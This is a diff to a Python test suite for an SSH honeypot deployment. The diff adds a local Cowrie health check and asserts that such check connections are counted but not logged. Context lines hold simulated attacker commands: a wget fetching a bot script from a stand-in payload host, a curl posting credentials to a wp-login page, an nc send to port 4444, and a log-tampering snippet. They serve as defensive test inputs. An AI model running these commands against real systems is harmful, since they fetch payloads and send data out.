@@ -14,6 +14,13 @@ ROOT_EVENTS = [f"/var/lib/holoscope/{source}/events/20261201.jsonl" for source i
 SITE = {"sensor-1": "lab-1", "sensor-2": "lab-2"}
 BUCKETS = {"raw/files/": "programs", "raw/": "recordings"}
 SCRIPT = b"#!/bin/sh\necho lab\n"  # content of /bot.sh, see servers.py
+# The connection of the check of Cowrie, which the check makes from the pod itself when the log is older than 5 minutes.
+CHECK = """
+import socket
+with socket.create_connection(("127.0.0.1", 2222), 3) as s:
+    s.settimeout(5)
+    print(s.recv(4).decode())
+"""
 # An attacker who controls Cowrie changes the directories of its logs and captured files.
 TAMPER = """
 import os
@@ -63,6 +70,7 @@ def check_logs():
     answer = session("203.0.113.70", "cd /tmp; wget http://payload.example/bot.sh; cat bot.sh")
     ssh("internet", "curl -s -o /dev/null --interface 192.0.2.78 -d 'log=admin&pwd=collected' http://203.0.113.5/wp-login.php; "
                     "echo -n 'collected probe' | nc -w 2 -s 192.0.2.79 203.0.113.98 4444")
+    banner = kubectl(f"-n sensor-1 exec -i ds/ssh -- {PYTHON} -", CHECK)
     time.sleep(2)
     before = pods("ssh")
     kubectl("-n sensor-1 delete pod -l holoscope.io/experiment=ssh --wait=false")
@@ -96,6 +104,12 @@ def check_logs():
     captured = [json.loads(line) for line in ssh("sensor-1", "sudo sh -c 'cat /var/lib/holoscope/logs/events/*.jsonl'").splitlines()]
     kinds = {e["source"] for e in captured if e["event"] == "captured-file" and e["sha256"] in files}
     expect("events name the source of the captured files", {"downloads", "tty"} <= kinds, kinds)
+    counted = {e["source"]: e["lines"] for e in captured if e["event"] == "check-lines" and e["honeypot"] == "ssh" and e["@timestamp"] >= start}
+    named = [e for e in cowrie if e.get("src_ip") == "127.0.0.1"] + [e for e in output if ",127.0.0.1] " in e.get("text", "")]
+    named += [e for e in connections if "127.0.0.1" in (e.get("source_ip"), e.get("destination_ip"))]
+    expect("Cowrie: the lines of a check connection are counted, and nothing of the connection is stored",
+           banner.strip() == "SSH-" and counted.get("events", 0) >= 2 and counted.get("output", 0) >= 3 and not named,
+           f"{banner.strip()}, {counted}, {named[:2]}")
 
 
 def check_tampering():
